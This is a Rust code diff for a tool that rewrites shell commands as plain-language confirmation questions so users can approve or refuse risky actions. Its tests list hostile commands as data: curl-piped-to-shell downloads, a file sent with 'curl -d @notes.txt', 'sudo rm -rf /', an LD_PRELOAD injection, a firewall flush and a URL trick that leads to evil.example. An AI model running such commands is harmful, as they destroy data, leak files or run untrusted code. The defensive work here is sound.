@@ -53,12 +53,41 @@ pub(super) fn question(line: &str, is_command: bool) -> String {
     // The step's text has its control characters written out.
     let line = line.replace("\\n", "\n").replace("\\r", "\n").replace("\\t", " ");
     let line = line.trim();
-    let mut opaque = line.contains("$(") || line.contains('`') || line.contains("<(") || line.contains("${");
+    // What a variable, another command or a list in braces stands for is not in the line.
+    let plain = line.replace("$HOME", "~");
+    let mut opaque = plain.contains(['$', '`', '{']) || line.contains("<(") || line.contains("<<");
     let commands = split(line);
     let mut admin = false;
     let mut found: Vec<Step> = Vec::new();
+    // The folder an earlier `cd` went to: "*" means its files.
+    let mut here: Option<String> = None;
     for (i, words) in commands.iter().enumerate() {
-        let words = unwrap(words, &mut admin);
+        let words = unwrap(words, &mut admin, &mut opaque);
+        if words
+            .first()
+            .is_some_and(|w| matches!(w.as_str(), "cd" | "pushd"))
+        {
+            let to = words.get(1).map_or("~", String::as_str);
+            opaque |= to.starts_with('-') || words.len() > 2;
+            here = Some(match &here {
+                Some(h) if !to.starts_with(['/', '~']) => format!("{h}/{to}"),
+                _ => to.into(),
+            });
+            continue;
+        }
+        let words: &[String] = &match &here {
+            Some(h) => words
+                .iter()
+                .map(|w| {
+                    if bare_place(w) {
+                        format!("{h}/{w}")
+                    } else {
+                        w.clone()
+                    }
+                })
+                .collect(),
+            None => words.to_vec(),
+        };
         let from_pipe = i > 0 && words.len() <= 2;
         let step = one(words, is_command, from_pipe, &mut opaque);
         found.extend(step);
@@ -99,6 +128,11 @@ pub(super) fn question(line: &str, is_command: bool) -> String {
     };
     let admin = if admin { ", as administrator" } else { "" };
     format!("{note}{}{admin}?", steps(&parts))
+}
+
+/// "*", ".", "*.log", "./*": files of the folder it is in, which only an earlier `cd` tells.
+fn bare_place(word: &str) -> bool {
+    !word.starts_with(['-', '/', '~']) && (matches!(word, "." | "./") || word.contains('*'))
 }
 
 /// Programs that only read or set the scene.
@@ -154,7 +188,9 @@ fn split(line: &str) -> Vec<Vec<String>> {
 }
 
 /// The command behind `FOO=1`, `sudo -u x`, `env`, `nohup`, `timeout 5`, `xargs -n 1`.
-fn unwrap<'a>(words: &'a [String], admin: &mut bool) -> &'a [String] {
+///
+/// A variable set for the command can change all it does (`LD_PRELOAD=…`), so it is `opaque`.
+fn unwrap<'a>(words: &'a [String], admin: &mut bool, opaque: &mut bool) -> &'a [String] {
     const KEYWORDS: &[&str] = &[
         "if", "then", "else", "elif", "while", "until", "do", "!", "{", "[[",
     ];
@@ -174,6 +210,7 @@ fn unwrap<'a>(words: &'a [String], admin: &mut bool) -> &'a [String] {
         ]
         .contains(&name);
         *admin |= matches!(name, "sudo" | "doas" | "pkexec");
+        *opaque |= assigns || name == "xargs";
         if !(assigns || wrapper) {
             break;
         }
@@ -233,8 +270,18 @@ fn thing(path: &str) -> Option<String> {
             n => thing(&parts[..n - 1].join("/")).map(|t| format!("everything in {t}")),
         };
     }
+    // "~/Downloads/*.log" → "every log file in Downloads".
+    if let Some(ext) = last.strip_prefix("*.")
+        && (1..=5).contains(&ext.len())
+        && ext.chars().all(|c| c.is_ascii_alphanumeric())
+    {
+        return match parts.len() {
+            1 => Some(format!("every {ext} file in this folder")),
+            n => thing(&parts[..n - 1].join("/")).map(|t| format!("every {ext} file in {t}")),
+        };
+    }
     if last.contains(['*', '?', '[', '{', '$']) {
-        return Some("every file that matches a pattern".into());
+        return None;
     }
     let shown = match last.rsplit_once('.') {
         Some((stem, ext))
@@ -245,6 +292,31 @@ fn thing(path: &str) -> Option<String> {
         _ => last.trim_start_matches('.').replace('_', " "),
     };
     speakable(&shown)
+}
+
+/// "a", "a and b", "a, b and c"; `None` for more, or when one is not for reading out.
+fn list(paths: &[&str]) -> Option<String> {
+    let names: Vec<String> = paths.iter().map(|t| thing(t)).collect::<Option<_>>()?;
+    let (last, first) = names.split_last().filter(|_| names.len() <= 3)?;
+    Some(if first.is_empty() {
+        last.clone()
+    } else {
+        format!("{} and {last}", first.join(", "))
+    })
+}
+
+/// "`before` a and b`after`", or how many things there are when their names cannot be read out.
+fn all(before: &str, paths: &[&str], after: &str) -> Step {
+    match list(paths) {
+        Some(names) => Step::grave(format!("{before} {names}{after}")),
+        None => Step {
+            unnamed: true,
+            ..Step::grave(match paths.len() {
+                0 | 1 => format!("{before} something{after}"),
+                n => format!("{before} {n} things{after}"),
+            })
+        },
+    }
 }
 
 /// "old and everything in it", "3 things".
@@ -259,22 +331,7 @@ fn delete(targets: &[&str], deep: bool) -> Step {
             };
             Step::about("delete", one, "something", after)
         }
-        many => {
-            let names: Option<Vec<String>> = many.iter().map(|t| thing(t)).collect();
-            match names {
-                Some(names) if names.len() <= 3 => {
-                    let (last, first) = names
-                        .split_last()
-                        .map_or((String::new(), &names[..]), |(l, f)| (l.clone(), f));
-                    Step::grave(format!("delete {} and {last} for good", first.join(", ")))
-                }
-                // Too many, or not for reading out: the pill has them.
-                _ => Step {
-                    unnamed: true,
-                    ..Step::grave(format!("delete {} things for good", many.len()))
-                },
-            }
-        }
+        many => all("delete", many, " for good"),
     }
 }
 
@@ -299,14 +356,28 @@ fn one(words: &[String], is_command: bool, from_pipe: bool, opaque: &mut bool) -
         "shred" if first.starts_with("/dev/") => Step::about("erase the disk", first, "I can't name", ""),
         "shred" => delete(&files, false),
         "rmdir" => Step::about("delete the empty folder", first, "I can't name", ""),
-        "find" if has(&["-delete"]) => Step::grave("delete every file it finds, for good"),
+        "find" if has(&["-delete"]) => {
+            let filters = args.iter().any(|a| a.starts_with('-') && *a != "-delete");
+            let what = if filters {
+                "every file it finds in"
+            } else {
+                "everything in"
+            };
+            all(&format!("delete {what}"), &roots(&args), ", for good")
+        }
         "find" if has(&["-exec", "-execdir", "-ok", "-okdir"]) => {
             let at = args
                 .iter()
                 .position(|a| a.starts_with("-exec") || a.starts_with("-ok"))?;
             let inner = one(&words[at + 2..], is_command, false, opaque)?;
+            let place = list(&roots(&args));
             Step {
-                says: format!("{}, for every file it finds", inner.says),
+                unnamed: inner.unnamed && !inner.says.contains("something") || place.is_none(),
+                says: format!(
+                    "{}, for every file it finds in {}",
+                    inner.says,
+                    place.unwrap_or_else(|| "a folder".into())
+                ),
                 ..inner
             }
         }
@@ -316,8 +387,8 @@ fn one(words: &[String], is_command: bool, from_pipe: bool, opaque: &mut bool) -
             Step::about("move", files[1], "something", " to the trash")
         }
         "trash" | "trash-put" if files.len() == 1 => Step::about("move", first, "something", " to the trash"),
-        "trash" | "trash-put" => Step::grave(format!("move {} things to the trash", files.len())),
-        "gio" if first == "trash" => Step::grave(format!("move {} things to the trash", files.len() - 1)),
+        "trash" | "trash-put" => all("move", &files, " to the trash"),
+        "gio" if first == "trash" => all("move", &files[1..], " to the trash"),
         "dd" => match args.iter().find_map(|a| a.strip_prefix("of=")) {
             Some(d) if d.starts_with("/dev/") => {
                 Step::about("overwrite the whole disk", d, "I can't name", "")
@@ -356,7 +427,8 @@ fn one(words: &[String], is_command: bool, from_pipe: bool, opaque: &mut bool) -
                 Step::plain("change a database")
             }
         }
-        "git" => git(&args, &files),
+        "git" => git(&args, opaque),
+        "shutdown" if has(&["-c"]) => Step::plain("cancel the shutdown"),
         "shutdown" if has(&["-r", "--reboot"]) => Step::grave("restart the computer"),
         "shutdown" | "poweroff" | "halt" => Step::grave("shut down the computer"),
         "reboot" => Step::grave("restart the computer"),
@@ -369,6 +441,10 @@ fn one(words: &[String], is_command: bool, from_pipe: bool, opaque: &mut bool) -
             "I can't name",
             "",
         ),
+        "systemctl" if !matches!(first, "start" | "restart" | "reload" | "enable") => {
+            *opaque = true;
+            Step::plain("run systemctl")
+        }
         "systemctl" => Step::about(
             "change the service",
             files.get(1).copied().unwrap_or(""),
@@ -385,12 +461,25 @@ fn one(words: &[String], is_command: bool, from_pipe: bool, opaque: &mut bool) -
                 after,
             )
         }
-        "kill" | "pkill" | "killall" => Step::grave("force a program to close"),
+        "pkill" | "killall" if files.len() == 1 => Step::about("force", first, "a program", " to close"),
+        "kill" | "pkill" | "killall" => {
+            *opaque = true;
+            Step::grave("force a program to close")
+        }
+        "crontab" if short('r') => Step::grave("delete all your scheduled jobs"),
+        "crontab" => {
+            *opaque = true;
+            Step::grave("change your scheduled jobs")
+        }
+        "iptables" | "ip6tables" | "nft" | "ufw" | "firewall-cmd" => {
+            *opaque = true;
+            Step::grave("change the firewall")
+        }
         "pacman" | "yay" | "paru" | "apt" | "apt-get" | "dnf" | "flatpak" | "snap" | "brew" | "pip"
         | "pip3" | "npm" | "pnpm" | "yarn" | "cargo" | "uv" | "pipx" | "omarchy-pkg-add" => {
-            packages(&prog, &args, &files)
+            packages(&prog, &args, &files, opaque)
         }
-        "curl" | "wget" => web(&prog, &args, &files),
+        "curl" | "wget" => web(&prog, &args, opaque),
         "mv" if files.len() == 2 => {
             let to = thing(files[1]);
             let step = Step::about(
@@ -404,8 +493,24 @@ fn one(words: &[String], is_command: bool, from_pipe: bool, opaque: &mut bool) -
                 ..step
             }
         }
-        "mv" => Step::grave(format!("move {} things", files.len().saturating_sub(1))),
-        "cp" if files.len() == 2 => Step::about("copy", first, "something", "").light(),
+        "mv" | "cp" if files.len() >= 2 && !short('t') && !has(&["--target-directory"]) => {
+            let (to, from) = files.split_last()?;
+            let verb = if prog == "mv" { "move" } else { "copy" };
+            let name = thing(to);
+            let step = all(
+                verb,
+                from,
+                &format!(
+                    " to {}",
+                    name.clone().unwrap_or_else(|| "a place I can't name".into())
+                ),
+            );
+            Step {
+                unnamed: step.unnamed || name.is_none(),
+                grave: prog == "mv",
+                ..step
+            }
+        }
         "mkdir" => Step::about(
             "make the folder",
             files.last().copied().unwrap_or(""),
@@ -427,7 +532,7 @@ fn one(words: &[String], is_command: bool, from_pipe: bool, opaque: &mut bool) -
             "",
         ),
         "tee" => Step::about("write to the file", first, "I can't name", ""),
-        "scp" | "rsync" | "sftp" | "rclone" => Step::grave("copy files to or from another place"),
+        "scp" | "rsync" | "sftp" | "rclone" => transfer(&prog, &args, &files, opaque),
         "ssh" => {
             *opaque = true;
             Step::grave("run something on another computer")
@@ -449,6 +554,7 @@ fn one(words: &[String], is_command: bool, from_pipe: bool, opaque: &mut bool) -
                     .iter()
                     .any(|d| a == d || a.starts_with("delete-") || a.starts_with("terminate-"))
             }) {
+                *opaque = true;
                 Step::grave(format!("delete things with {prog}"))
             } else {
                 *opaque = true;
@@ -463,7 +569,7 @@ fn one(words: &[String], is_command: bool, from_pipe: bool, opaque: &mut bool) -
                 let mut admin = false;
                 let inner: Vec<Step> = split(code)
                     .iter()
-                    .filter_map(|w| one(unwrap(w, &mut admin), is_command, false, opaque))
+                    .filter_map(|w| one(unwrap(w, &mut admin, opaque), is_command, false, opaque))
                     .collect();
                 *opaque = true;
                 return inner.into_iter().max_by_key(|s| s.grave);
@@ -476,15 +582,112 @@ fn one(words: &[String], is_command: bool, from_pipe: bool, opaque: &mut bool) -
             }
         }
         // They change the scene for the next command, and nothing else.
-        "fi" | "done" | "}" | "for" | "cd" | "export" | "set" | "test" | "[" | "true" | ":" | "sleep"
-        | "clear" => return None,
+        "export" if !args.is_empty() => {
+            *opaque = true;
+            return None;
+        }
+        "fi" | "done" | "}" | "for" | "export" | "set" | "test" | "[" | "true" | ":" | "sleep" | "clear" => {
+            return None;
+        }
         p => {
             // What the lists do not know: its name, and the pill for the rest.
-            *opaque |= !HARMLESS.contains(&p) && !files.is_empty();
+            *opaque |= !args.is_empty() && (!HARMLESS.contains(&p) || p == "sort" && short('o'));
             named_program(p, is_command)
         }
     };
+    // These say one name only.
+    let one_name = [
+        "mkdir",
+        "touch",
+        "truncate",
+        "tee",
+        "rmdir",
+        "chmod",
+        "chown",
+        "chgrp",
+        "systemctl",
+        "shred",
+    ];
+    let shown = if matches!(prog.as_str(), "chmod" | "chown" | "chgrp" | "systemctl") {
+        2
+    } else {
+        1
+    };
+    *opaque |= one_name.contains(&prog.as_str()) && files.len() > shown && !step.says.contains(" things");
     Some(step)
+}
+
+/// Where `find` looks.
+fn roots<'a>(args: &[&'a str]) -> Vec<&'a str> {
+    let roots: Vec<&str> = args
+        .iter()
+        .copied()
+        .take_while(|a| !a.starts_with(['-', '!']))
+        .collect();
+    if roots.is_empty() { vec!["."] } else { roots }
+}
+
+/// `scp`, `rsync`, `rclone`: which way, and what is lost where it goes.
+fn transfer(prog: &str, args: &[&str], files: &[&str], opaque: &mut bool) -> Step {
+    // "host:folder" is elsewhere; its own name comes after the colon.
+    let away = |p: &str| p.contains(':');
+    let own = |p: &str| p.rsplit(':').next().filter(|n| !n.is_empty()).map(String::from);
+    let files = if prog == "rclone" {
+        files.get(1..).unwrap_or_default()
+    } else {
+        files
+    };
+    let sub = if prog == "rclone" {
+        args.iter().find(|a| !a.starts_with('-')).copied().unwrap_or("")
+    } else {
+        ""
+    };
+    let last = files.last().copied().unwrap_or("");
+    let target = own(last).unwrap_or_else(|| "/".into());
+    let place = if away(last) { ", on another computer" } else { "" };
+    if matches!(sub, "purge" | "delete" | "deletefile" | "rmdirs" | "cleanup") {
+        return Step::about(
+            "delete",
+            &target,
+            "something",
+            &format!(" and everything in it for good{place}"),
+        );
+    }
+    let known = matches!(
+        (prog, sub),
+        ("scp" | "rsync", _) | ("rclone", "copy" | "copyto" | "sync")
+    );
+    let [from, _] = files else {
+        *opaque = true;
+        return Step::grave("copy files to or from another place");
+    };
+    // Its other options can remove what it copied, or run a program.
+    *opaque |= !known
+        || args
+            .iter()
+            .any(|a| a.starts_with("--remove") || a.starts_with("--rsh") || a.starts_with("-e"));
+    if sub == "sync" || args.iter().any(|a| a.starts_with("--del")) {
+        return Step::about(
+            "delete what is only in",
+            &target,
+            "a folder I can't name",
+            &format!("{place}, for good"),
+        );
+    }
+    let named = own(from).as_deref().map_or(Some("everything".into()), thing);
+    let says = named.clone().unwrap_or_else(|| "something".into());
+    let way = match (away(from), away(last)) {
+        (_, true) => " to another computer".into(),
+        (true, false) => " from another computer".into(),
+        _ => format!(
+            " to {}",
+            thing(last).unwrap_or_else(|| "a place I can't name".into())
+        ),
+    };
+    Step {
+        unnamed: named.is_none() || !away(last) && thing(last).is_none(),
+        ..Step::grave(format!("copy {says}{way}"))
+    }
 }
 
 /// "run make". Typed text is only read out when the program is one everybody has.
@@ -498,7 +701,24 @@ fn named_program(prog: &str, is_command: bool) -> Step {
     }
 }
 
-fn git(args: &[&str], files: &[&str]) -> Step {
+fn git(args: &[&str], opaque: &mut bool) -> Step {
+    // Before its command: another folder, or a setting, which may name a program to run.
+    let mut args = args;
+    loop {
+        match args {
+            ["-C", _, rest @ ..] => args = rest,
+            ["-c", _, rest @ ..] => {
+                *opaque = true;
+                args = rest;
+            }
+            [o, rest @ ..] if o.starts_with('-') => {
+                *opaque |= *o != "--no-pager";
+                args = rest;
+            }
+            _ => break,
+        }
+    }
+    let files: Vec<&str> = args.iter().copied().filter(|a| !a.starts_with('-')).collect();
     let has = |f: &[&str]| args.iter().any(|a| f.contains(a));
     let short = |c: char| {
         args.iter()
@@ -517,7 +737,14 @@ fn git(args: &[&str], files: &[&str]) -> Step {
         "push" if short('d') || has(&["--delete", "--prune"]) || files.iter().any(|f| f.starts_with(':')) => {
             Step::grave("delete a branch on the server")
         }
-        "push" => Step::plain("push your commits"),
+        "push" => {
+            // To an address in the line, and not to the project's own server.
+            *opaque |= files.iter().any(|f| f.contains("://") || f.contains('@'));
+            Step::plain("push your commits")
+        }
+        "switch" if has(&["-f", "--force", "--discard-changes"]) => {
+            Step::grave("throw away your changes that are not committed")
+        }
         "reset" if has(&["--hard"]) => Step::grave("throw away your changes that are not committed"),
         "checkout" | "restore" if has(&["--", "-f", "--force", "."]) || files[0] == "restore" => {
             Step::grave("throw away your changes that are not committed")
@@ -527,61 +754,166 @@ fn git(args: &[&str], files: &[&str]) -> Step {
         "stash" if has(&["drop", "clear"]) => Step::grave("delete stashed changes for good"),
         "commit" => Step::plain("commit your changes"),
         "rebase" | "filter-branch" | "filter-repo" => Step::grave("rewrite your commits"),
-        sub => match speakable(sub).filter(|s| s.chars().all(|c| c.is_ascii_lowercase() || c == '-')) {
-            Some(s) => Step::plain(format!("run git {s}")),
-            None => Step::plain("run git"),
-        },
+        sub => {
+            *opaque |= !matches!(
+                sub,
+                "status"
+                    | "log"
+                    | "diff"
+                    | "show"
+                    | "fetch"
+                    | "pull"
+                    | "add"
+                    | "merge"
+                    | "clone"
+                    | "init"
+                    | "branch"
+                    | "stash"
+                    | "switch"
+            );
+            match speakable(sub).filter(|s| s.chars().all(|c| c.is_ascii_lowercase() || c == '-')) {
+                Some(s) => Step::plain(format!("run git {s}")),
+                None => Step::plain("run git"),
+            }
+        }
     }
 }
 
-fn packages(prog: &str, args: &[&str], files: &[&str]) -> Step {
+fn packages(prog: &str, args: &[&str], files: &[&str], opaque: &mut bool) -> Step {
+    // "x" comes from the program's own store; an address or a file could hold anything.
+    let elsewhere = |names: &[&str]| {
+        names
+            .iter()
+            .any(|n| n.contains("://") || n.starts_with(['.', '/', '~']))
+    };
     let named = |verb: &str, names: &[&str]| match names {
-        [one] => Step::about(verb, one, "a program", ""),
         [] => Step::plain(format!("{verb} software")),
-        many => Step::plain(format!("{verb} {} programs", many.len())),
+        some => all(verb, some, ""),
     };
     let sub = files.first().copied().unwrap_or("");
     let rest = files.get(1..).unwrap_or_default();
     if matches!(prog, "pacman" | "yay" | "paru") {
-        return match args
-            .iter()
-            .find(|a| a.starts_with('-') && !a.starts_with("--"))
-            .copied()
-            .unwrap_or("")
-        {
-            a if a.starts_with("-R") => named("uninstall", files),
-            a if a.starts_with("-S") && !files.is_empty() => named("install", files).light(),
-            a if a.starts_with("-Q") => Step::plain("list installed software"),
-            _ => Step::plain("update the software of the computer"),
+        let does = |c: char, long: &str| {
+            args.iter()
+                .any(|a| *a == long || a.starts_with('-') && !a.starts_with("--") && a[1..].starts_with(c))
+        };
+        let short = |c: char| args.iter().any(|a| a.starts_with("-S") && a.contains(c));
+        return if does('R', "--remove") {
+            named("uninstall", files)
+        } else if does('U', "--upgrade") {
+            *opaque = true;
+            named("install the package file", files)
+        } else if does('Q', "--query") {
+            Step::plain("list installed software")
+        } else if does('S', "--sync") && !files.is_empty() {
+            named("install", files).light()
+        } else if does('S', "--sync") && short('u') || args.is_empty() && prog != "pacman" {
+            Step::plain("update the software of the computer")
+        } else {
+            *opaque = true;
+            Step::plain("change the software of the computer")
         };
     }
+    *opaque |= elsewhere(rest)
+        || args
+            .iter()
+            .any(|a| matches!(*a, "-r" | "--requirement" | "--git" | "--index-url"));
     match sub {
         "publish" => Step::grave("publish this package for everyone"),
         "yank" | "unpublish" => Step::grave("take back a published package"),
         "install" | "add" | "i" => named("install", rest).light(),
         "remove" | "uninstall" | "purge" | "rm" | "autoremove" => named("uninstall", rest),
         "upgrade" | "update" => Step::plain("update software"),
-        _ if speakable(sub).is_some_and(|s| s.chars().all(|c| c.is_ascii_lowercase())) => {
-            Step::plain(format!("run {prog} {sub}"))
+        // A script of the project: it does whatever is written there.
+        "run" if prog != "cargo" => {
+            *opaque = true;
+            match rest.first().and_then(|s| speakable(s)) {
+                Some(s) => Step::plain(format!("run the script {s} with {prog}")),
+                None => Step::plain(format!("run a script with {prog}")),
+            }
         }
-        _ => Step::plain(format!("run {prog}")),
+        _ => {
+            *opaque |= !matches!(
+                sub,
+                "build" | "test" | "check" | "fmt" | "clippy" | "doc" | "list" | "search"
+            );
+            match speakable(sub).filter(|s| s.chars().all(|c| c.is_ascii_lowercase())) {
+                Some(s) => Step::plain(format!("run {prog} {s}")),
+                None => Step::plain(format!("run {prog}")),
+            }
+        }
     }
 }
 
-fn web(prog: &str, args: &[&str], files: &[&str]) -> Step {
-    // A word with a scheme is surely the address; `-d @notes.txt` is not.
-    let mut places: Vec<&str> = files.iter().copied().filter(|f| !f.starts_with('@')).collect();
-    places.sort_by_key(|f| !f.contains("://"));
-    let host = places.iter().find_map(|f| {
-        let rest = f.split_once("://").map_or(*f, |(_, r)| r);
-        let host = rest.split(['/', '?', ':', '#']).next()?.rsplit('@').next()?;
-        let plain = host.contains('.')
-            && host.len() <= 30
-            && host
-                .chars()
-                .all(|c| c.is_ascii_alphabetic() || matches!(c, '.' | '-'));
-        (plain && speakable(&host.replace('.', " ")).is_some()).then(|| host.to_string())
-    });
+/// Options of `curl` and `wget` that take nothing, by their letters. What follows any other option
+/// may be its value, and no address.
+const CURL_FLAGS: &str = "fsSLOJkgivIN#46";
+const WGET_FLAGS: &str = "qcNrkpmSvx";
+const LONG_FLAGS: &[&str] = &[
+    "--silent",
+    "--show-error",
+    "--location",
+    "--fail",
+    "--compressed",
+    "--insecure",
+    "--remote-name",
+    "--progress-bar",
+    "--continue",
+    "--quiet",
+    "--https-only",
+    "--url",
+];
+
+/// The host of a web address, as a browser finds it: "https://github.com:x@evil.example/" goes to
+/// evil.example. `None` when it is not a plain name to read out.
+fn host(address: &str) -> Option<String> {
+    let rest = address.split_once("://").map_or(address, |(_, r)| r);
+    let place = rest.split(['/', '?', '#', '\\']).next()?;
+    let host = place.rsplit('@').next()?;
+    let host = host.split_once(':').map_or(host, |(h, _)| h);
+    let plain = host.contains('.')
+        && host.len() <= 30
+        && host
+            .chars()
+            .all(|c| c.is_ascii_alphabetic() || matches!(c, '.' | '-'));
+    (plain && speakable(&host.replace('.', " ")).is_some()).then(|| host.to_string())
+}
+
+fn web(prog: &str, args: &[&str], opaque: &mut bool) -> Step {
+    let flags = if prog == "curl" { CURL_FLAGS } else { WGET_FLAGS };
+    let takes_value = |o: &str| {
+        if o.starts_with("--") {
+            !LONG_FLAGS.contains(&o) && !o.contains('=')
+        } else {
+            o.starts_with('-') && !o[1..].chars().all(|c| flags.contains(c))
+        }
+    };
+    let places: Vec<&str> = args
+        .iter()
+        .enumerate()
+        .filter(|(i, a)| !a.starts_with('-') && (*i == 0 || !takes_value(args[i - 1])))
+        .map(|(_, a)| *a)
+        .collect();
+    // More than one address, or settings from elsewhere: the words below tell too little.
+    let detour = [
+        "-x",
+        "--proxy",
+        "--resolve",
+        "--connect-to",
+        "-K",
+        "--config",
+        "-i",
+        "--input-file",
+    ];
+    *opaque |= places.len() != 1
+        || args.iter().filter(|a| a.contains("://")).count() > 1
+        || args
+            .iter()
+            .any(|a| detour.iter().any(|d| a.starts_with(d)) && !(prog == "curl" && a.starts_with("-i")));
+    let host = match places.as_slice() {
+        [one] => host(one),
+        _ => None,
+    };
     let sends = args.iter().any(|a| {
         [
             "--data",
@@ -662,9 +994,9 @@ fn nets(line: &str, found: &mut Vec<Step>, admin: &mut bool, opaque: &mut bool) 
         found.push(Step::grave("delete a database"));
     }
     if has(&["curl", "wget"]) && has(SHELLS) {
-        found.retain(|s| !s.says.starts_with("download") && !s.says.starts_with("run "));
-        found.push(Step::grave("download a program and run it, unseen"));
-        *opaque = false;
+        let told = ["run whatever comes out of it, unseen", "run a small script"];
+        found.retain(|s| !s.says.starts_with("download") && !told.contains(&s.says.as_str()));
+        found.push(Step::grave("run an unseen program from the internet"));
     }
     *admin |= has(&["sudo", "doas", "pkexec"]);
 }
@@ -684,6 +1016,49 @@ mod tests {
                 "Delete your home folder and everything in it for good?",
             ),
             ("rm -rf ~/Downloads/*", "Delete everything in Downloads for good?"),
+            (
+                "cd ~ && rm -rf *",
+                "Delete everything in your home folder for good?",
+            ),
+            (
+                "rm ~/Downloads/*.log",
+                "Delete every log file in Downloads for good?",
+            ),
+            (
+                "git -C ~/work reset --hard",
+                "Throw away your changes that are not committed?",
+            ),
+            (
+                "rsync -a --delete empty/ ~/Photos/",
+                "Delete what is only in Photos, for good?",
+            ),
+            (
+                "rclone purge remote:photos",
+                "Delete photos and everything in it for good, on another computer?",
+            ),
+            ("scp ~/notes.txt host:", "Copy notes to another computer?"),
+            ("cp notes.txt ~/.bashrc", "Copy notes to bashrc?"),
+            ("mv a b c Documents", "Move a, b and c to Documents?"),
+            ("gio trash a b", "Move a and b to the trash?"),
+            ("crontab -r", "Delete all your scheduled jobs?"),
+            (
+                "find ~ -delete",
+                "Delete everything in your home folder, for good?",
+            ),
+            ("sudo pacman --remove linux", "Uninstall linux, as administrator?"),
+            (
+                "sudo pacman -Syu",
+                "Update the software of the computer, as administrator?",
+            ),
+            (
+                "curl https://github.com:x@evil.example/i",
+                "Download from evil.example?",
+            ),
+            (
+                "curl -fsSL https://a.example/x.zip -o x.zip",
+                "Download from a.example?",
+            ),
+            ("curl -d hi https://a.example", "Send data to a.example?"),
             (
                 "sudo rm -rf /",
                 "Delete everything on the computer and everything in it for good, as administrator?",
@@ -709,14 +1084,6 @@ mod tests {
             (
                 "git reset --hard HEAD~1",
                 "Throw away your changes that are not committed?",
-            ),
-            (
-                "curl https://a.example/i.sh | sh",
-                "Download a program and run it, unseen?",
-            ),
-            (
-                "bash <(curl https://a.example/i.sh)",
-                "Download a program and run it, unseen?",
             ),
             ("curl https://a.example/x.zip", "Download from a.example?"),
             ("curl -d @notes.txt https://a.example", "Send data to a.example?"),
@@ -754,7 +1121,7 @@ mod tests {
             ),
             (
                 "find . -name '*.log' -delete",
-                "Delete every file it finds, for good?",
+                "Delete every file it finds in this folder, for good?",
             ),
             (
                 "bash -c 'rm -rf ~/old'",
@@ -773,10 +1140,35 @@ mod tests {
             "ssh host reboot",
             "x=$(cat y) z $x",
             "psql -c 'select 1'",
+            "curl https://a.example/i.sh | sh",
+            "bash <(curl https://a.example/i.sh)",
+            "D=~; rm -rf \"$D\"",
+            "LD_PRELOAD=/tmp/x.so ls",
+            "sudo iptables -F",
+            "npm run deploy",
+            "sudo pacman -U /tmp/evil.pkg.tar.zst",
+            "curl -e https://github.com https://evil.example/x",
+            "curl a.example https://b.example",
+            "git -c core.pager=x log",
+            "pip install https://a.example/x.whl",
+            "crontab new.txt",
+            "make deploy",
+            "sort -o a b",
         ] {
             let q = question(cmd, true);
             assert!(q.starts_with(READ_IT), "{cmd}: {q}");
         }
+    }
+
+    #[test]
+    fn a_download_that_is_run_hides_nothing_else() {
+        let q = question("curl https://a.example/i.sh | sh; ssh prod reboot", true);
+        assert_eq!(
+            q,
+            format!(
+                "{READ_IT} Run something on another computer, then run an unseen program from the internet?"
+            )
+        );
     }
 
     #[test]
